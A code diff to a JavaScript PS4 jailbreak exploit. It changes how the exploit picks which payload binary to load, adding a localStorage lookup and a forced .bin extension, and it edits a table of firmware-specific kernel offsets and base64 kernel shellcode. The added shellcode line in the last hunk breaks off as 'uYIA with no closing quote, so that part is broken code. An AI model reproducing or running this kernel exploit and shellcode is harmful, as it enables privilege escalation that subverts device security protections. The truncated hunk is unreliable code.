@@ -155,10 +155,18 @@ async function post_jailbreak() {
 }
 
 async function load_bin() {
-  const selectedFile =
-    typeof window.getSelectedPayloadFile === 'function'
-      ? window.getSelectedPayloadFile()
-      : 'payload.bin';
+  // التحقق من وجود الدالة وإلا استخدام الافتراضي
+  let selectedFile = 'payload.bin';
+  if (typeof window.getSelectedPayloadFile === 'function') {
+    selectedFile = window.getSelectedPayloadFile();
+  } else if (typeof localStorage !== 'undefined' && localStorage.getItem("ps4_payload_choice")) {
+    selectedFile = localStorage.getItem("ps4_payload_choice");
+  }
+  
+  if (!selectedFile.endsWith('.bin')) {
+    selectedFile += '.bin';
+  }
+
   const payloadPath = `src/ps4/${selectedFile}`;
   logger.info(`Loading payload binary: ${payloadPath}`);
 
@@ -242,7 +250,7 @@ const impl_map = {
       k_evf_cv_desc: 0x7a7b14,
       k_jmp_qword_ptr_rsi: 0x50ded,
       k_shellcode:
-        'uYIAAMAPMkjB4iCJwEgJwkiNikD+//8PIMBIJf///v8PIsC46wQAAL7rBAAAv5Dp//9BuOsAAABmiYETMCEAuOsEAABBuesAAABBuusAAABmiYHsskcAQbvrAAAAuJDp//9IgcItDAUAZomxIzAhAGaJuUMwIQBmRImBtH1iAMaBzQoAAOvGgb1yDQDrxoEBcw0A68aBfXMNAOvGgcFzDQDrxoFtdQ0A68aBHXoNAOvGge16DQDrZkSJiZ+GYgDHgZAEAAAAAAAAxoHCBAAA62ZEiZG5BAAAZkSJmbUEAADGgcbBCADrZomB1CohAMeBiDAhAJDpPAHHgWCrLQBIMcDDxoEqxBkAN8aBLcQZADfHgdArEAECAAAASImR2CsQAceB/CsQAQEAAAAPIMBIDQAAAQAPIsAxwMM==',
+        'uYIAAMAPMkjB4iCJwEgJwkiNikD+//8PIMBIJf///v8PIsC46wQAAL7rBAAAv5Dp//9BuOsAAABmiYETMCEAuOsEAABBuesAAABBuusAAABmiYHsskcAQbvrAAAAuJDp//9IgcItDAUAZomxIzAhAGaJuUMwIQBmRImBtH1iAMaBzQoAAOvGgb1yDQDrxoEBcw0A68aBfXMNAOvGgcFzDQDrxoFtdQ0A68aBHXoNAOvGge16DQDrZkSJiZ+GYgDHgZAEAAAAAAAAxoHCBAAA62ZEiZG5BAAAZkSJmbUEAADGgcbBCADrZomB1CohAMeBiDAhAJDpPAHHgWCrLQBIMcDDxoEqxBkAN8aBLcQZADfHgdArEAECAAAASImR2CsQAceB/CsQAQEAAAAPIMBIDQAAAQAPIsAxwMM=',
     },
   },
   11: {
@@ -305,4 +313,4 @@ const impl_map = {
     0: {
       k_jmp_qword_ptr_rsi: 0x250be,
       k_shellcode:
-        'uYIAAMAPMkjB4iCJwEgJwkiNikD+//8PIMBIJf///
+        'uYIA
